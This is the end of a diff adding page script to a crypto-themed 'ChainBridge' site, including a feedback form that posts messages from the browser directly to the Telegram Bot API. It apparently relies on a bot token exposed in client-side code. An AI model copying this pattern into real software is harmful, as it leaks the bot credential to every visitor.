+  document.getElementById("modalSuccess").style.display = "none";
+  document.getElementById("modalError").style.display = "none";
+  const btn = document.getElementById("modalSubmitBtn");
+  if (btn) btn.disabled = false;
+  document.getElementById("modalBtnText").textContent = tabConfig[activeModalTab].btnText;
+}
+
+async function sendFeedback() {
+  const message = (document.getElementById("fbMessage").value || "").trim();
+  const msgEl = document.getElementById("fbMessage");
+  if (!message) {
+    msgEl.style.borderColor = "rgba(255,100,100,0.5)";
+    msgEl.focus();
+    setTimeout(() => { msgEl.style.borderColor = ""; }, 1500);
+    return;
+  }
+  const submitBtn = document.getElementById("fbSubmitBtn");
+  const btnText = document.getElementById("fbBtnText");
+  submitBtn.disabled = true;
+  btnText.textContent = "Sending…";
+  document.getElementById("feedbackError").style.display = "none";
+
+  const text = `💬 *ChainBridge General Feedback*\n\n${message}`;
+
+  try {
+    const res = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: TG_CHAT_ID, text, parse_mode: "Markdown" })
+    });
+    const data = await res.json();
+    if (data.ok) {
+      document.getElementById("feedbackForm").style.display = "none";
+      document.getElementById("feedbackSuccess").style.display = "block";
+    } else {
+      throw new Error(data.description || "Unknown error");
+    }
+  } catch (err) {
+    console.error("Telegram send error:", err);
+    document.getElementById("feedbackError").style.display = "block";
+    submitBtn.disabled = false;
+    btnText.textContent = "Send Message";
+  }
+}
+
+function resetFeedback() {
+  document.getElementById("fbMessage").value = "";
+  document.getElementById("feedbackForm").style.display = "block";
+  document.getElementById("feedbackSuccess").style.display = "none";
+  document.getElementById("feedbackError").style.display = "none";
+  const submitBtn = document.getElementById("fbSubmitBtn");
+  if (submitBtn) {
+    submitBtn.disabled = false;
+    document.getElementById("fbBtnText").textContent = "Send Message";
+  }
+}
+
+buildGrid();
+</script>
+</body>
+</html>
